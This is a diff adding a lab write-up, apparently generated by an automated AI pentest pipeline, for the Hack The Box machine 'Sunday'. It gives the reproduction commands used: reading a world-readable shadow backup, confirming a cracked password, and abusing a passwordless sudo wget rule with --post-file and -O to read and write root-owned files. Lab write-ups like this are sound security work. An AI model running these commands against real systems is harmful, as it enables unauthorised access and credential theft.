@@ -9,6 +9,59 @@
 
 ## Captured
 
-Blobs for this box live under `data/llm-blobs/` for the run active at the
-time; see the collector's `/api/health` run id. Placeholder: filled by the
-report step once the run is joined.
+- Collector LLM run `20261126T024001Z-8b01caa6` — 129 blobs referencing `10.129.138.50`.
+- ArTeX task `97`; local task DB status `done`; collector `dropped=0` recorded for the run.
+- Findings:
+
+  - **high** — World-readable /backup/shadow.backup credential exposure -> lateral move to sammy (user flag) (finding #189, `sensitive-file-exposure`)
+  - **high** — sammy is granted (root) NOPASSWD: <redacted>, which allows arbitrary root file read and write; reading /root/root.txt with sudo wget --post-file yielded the … (finding #190, `privilege-escalation (sudo misconfiguration)"
+`)
+
+## Evidence-backed expansion
+
+### Enumeration
+
+- Asset: 10.129.138.50 (hostname sunday), Oracle Solaris 11.4 X86, SunOS sunday 5.11 11.4.42.111.0 i86pc i386 i86pc. (finding #189)
+- Interface: SSH on tcp/22022, authenticated as sunny:sunday (any user able to read /backup). (finding #189)
+- Files: /backup/shadow.backup (319 B, -rw-r--r-- root:root) and /backup/agent22.backup (identical 319 B, -rw-r--r-- root:root), containing user:hash:lastchg fields from /etc/shadow, including sammy:$5$<password omitted>$i6SSPa0.u7Gd.<token omitted>:6445::::::. (finding #189)
+- Affected accounts: sammy (hash recovered), sunny (hash also exposed). (finding #189)
+- Host: sunday (SunOS 5.11 11.4.42.111.0 i86pc), HTB 10.129.138.50, SSH on port 22022. (finding #190)
+- Interface: sudo policy (/etc/sudoers or /etc/sudoers.d/*) — rules for user sammy. (finding #190)
+- Binary: GNU Wget 1.20.3 (built for solaris2.11). (finding #190)
+- Parameters abused: --post-file=<path> (read), -O <path> (write). (finding #190)
+- Prerequisite: credentials of sammy (from finding #189, world-readable /backup/shadow.backup). (finding #190)
+
+### Attack path
+
+Listed by local ARTEX finding id; each recorded finding supplies its own enumeration scope, path, and reproduction detail.
+
+**Finding #189 (high, `sensitive-file-exposure`) — World-readable /backup/shadow.backup credential exposure -> lateral move to sammy (user flag)**
+- **Attack path:** On the Solaris 11.4 host sunday (10.129.138.50), the directory /backup is world-readable (drwxr-xr-x root:root) and holds two 319-byte files, shadow.backup and agent22.backup, both mode 0644 (-rw-r--r-- root:root) containing a copy of /etc/shadow. Any authenticated low-privilege user (here sunny, uid 101) can read them; the SHA-256 crypt hash ($5$) for user sammy in the file cracks to cooldude!, which allows su - sammy and disclosure of /home/sammy/user.txt — a file that is otherwise 0640 sammy:root and unreadable to sunny.
+- **Reproduction / commands:** (1) Log in as the low-privileged user and confirm identity: c = paramiko.SSHClient(); c.set_missing_host_key_policy(paramiko.AutoAddPolicy()) c.connect('10.129.138.50', port=22022, username='sunny', password='sunday', timeout=15, allow_agent=False, look_for_keys=False) def … (2) List /backup and read the shadow copy: print(run("ls -la /backup; echo '=== content'; cat /backup/shadow.backup")) → both files -rw-r--r-- root root 319, and the full shadow content including sammy:$5$... and sunny:$5$.... (3) Confirm sammy's data is not otherwise reachable as sunny: print(run("cat /home/sammy/.bash_history")) → cat: cannot open /home/sammy/.bash_history: Permission denied. (4) Recover/verify the password from the hash. $5$ is salted SHA-256 crypt, so a dictionary candidate is confirmed by encryption and comparison against the stored salt <password omitted>: python3 -c "import crypt;print(crypt.crypt('cooldude!','\$5\$<password omitted>\$'))" …
+
+**Finding #190 (high, `privilege-escalation (sudo misconfiguration)"
+`) — sammy is granted (root) NOPASSWD: <redacted>, which allows arbitrary root file read and write; reading /root/root.txt with sudo wget --post-file yielded the root flag <hex …**
+- **Attack path:** On the Solaris host sunday (10.129.138.50), the low-privileged account sammy (uid 100) is granted a passwordless sudo rule for the full wget binary — (root) NOPASSWD: <redacted> — which gives that unprivileged user the ability to read any root-owned file (--post-file) and to write/create files owned by root (-O). Using this, /root/root.txt was read as root and the root flag obtained.
+- **Reproduction / commands:** (1) Connect as sammy (credentials recovered offline from /backup/shadow.backup, finding #189) and confirm the rule: ssh -p 22022 sammy@10.129.138.50 # or paramiko equivalent # User sammy may run the following commands on sunday: # (root) NOPASSWD: <redacted> (2) Confirm the unprivileged baseline is denied: ls -l /root/root.txt ; cat /root/root.txt ; echo RC=$? # /root/root.txt: Permission denied ; RC=2 (3) Because this wget build has no file:// support, start a one-shot POST-capturing HTTP listener on the box's own loopback as sammy and point the root-run wget at it: nohup python3 /tmp/li2.py 8900 /tmp/postB.out >/tmp/liB.log 2>&1 & sleep 1 sudo -n wget -q … (4) (Write primitive) Serve a payload from a loopback listener and let root-owned wget create the file: nohup python3 /tmp/li3.py 8902 >/tmp/liD.log 2>&1 & sleep 1 sudo -n wget -q -O /tmp/rootwrite_i1266 http://127.0.0.1:8902/f ; echo WGET_RC=$? ls -l /tmp/rootwrite_i1266 …
+
+### Privilege escalation
+
+- **Finding #189 (high) — World-readable /backup/shadow.backup credential exposure -> lateral move to sammy (user flag):** On the Solaris 11.4 host sunday (10.129.138.50), the directory /backup is world-readable (drwxr-xr-x root:root) and holds two 319-byte files, shadow.backup and agent22.backup, both mode 0644 (-rw-r--r-- root:root) containing a copy of /etc/shadow. Any authenticated low-privilege user (here sunny, uid 101) can read them; the SHA-256 crypt hash ($5$) for user sammy in the file cracks to cooldude!, which allows su - sammy and disclosure of /home/sammy/user.txt — a file that is …
+- **Finding #190 (high) — sammy is granted (root) NOPASSWD: <redacted>, which allows arbitrary root file read and write; reading /root/root.txt with sudo wget --post-file …:** On the Solaris host sunday (10.129.138.50), the low-privileged account sammy (uid 100) is granted a passwordless sudo rule for the full wget binary — (root) NOPASSWD: <redacted> — which gives that unprivileged user the ability to read any root-owned file (--post-file) and to write/create files owned by root (-O). Using this, /root/root.txt was read as root and the root flag obtained.
+
+### Outcome
+
+- Queue state `solved`; retired `true` (`notes/queue.json`, id 136).
+- Saved note metadata: user flag present (accepted); root flag present (accepted). Raw flag values remain in `flags.txt`.
+- Local ARTEX task DB: `tasks.id=97` has status `done`, completed `2026-11-27T04:26:16.991419+00:00`.
+- Findings recorded for this task: 2 (finding IDs #189, #190).
+- Measured impact recorded in finding reports: #189: Executed live against the target (paramiko SSH to 10.129.138.50:22022; no HTTP is involved — the exploit ran over an SSH command channel, so no HTTP request/response was bound and get_finding_traffic returned an empty binding list at version 0). Hashes exposed: 2 of the 10 lines … | #190: Read: 1 of 1 tested root-file read vectors returned root-owned content — sudo wget --post-file=/root/root.txt produced the exact 33-byte (32 hex + \n) root flag body; whereas the direct, non-sudo read as sammy failed (RC=2, Permission denied). The same vector read /etc/shadow as …
+
+### Source references
+
+- Queue entry: `notes/queue.json` (id 136, slug `sunday-136`, state `solved`, retired `true`).
+- Task record: `data/tasks/97/` (36 files; task name `HTB Sunday (10.129.138.50)`).
+- Local ARTEX task DB findings: #189, #190.
+- Captured transcripts: `data/transcripts/conv-190.jsonl`, `data/transcripts/conv-191.jsonl`, `data/transcripts/exp97-planner.jsonl`, `data/transcripts/exp97-worker-i1254.jsonl`, `data/transcripts/exp97-worker-i1259.jsonl`, `data/transcripts/exp97-worker-i1260.jsonl`, `data/transcripts/exp97-worker-i1266.jsonl`, `data/transcripts/exp97-worker-i1267.jsonl`, `data/transcripts/exp97-worker-i1268.jsonl`.
+- Collector LLM blobs: run `20261126T024001Z-8b01caa6` — 129 blobs referencing `10.129.138.50`.
+- Historical ARTEX run log: `.work/logs/box-136.log` (main checkout).
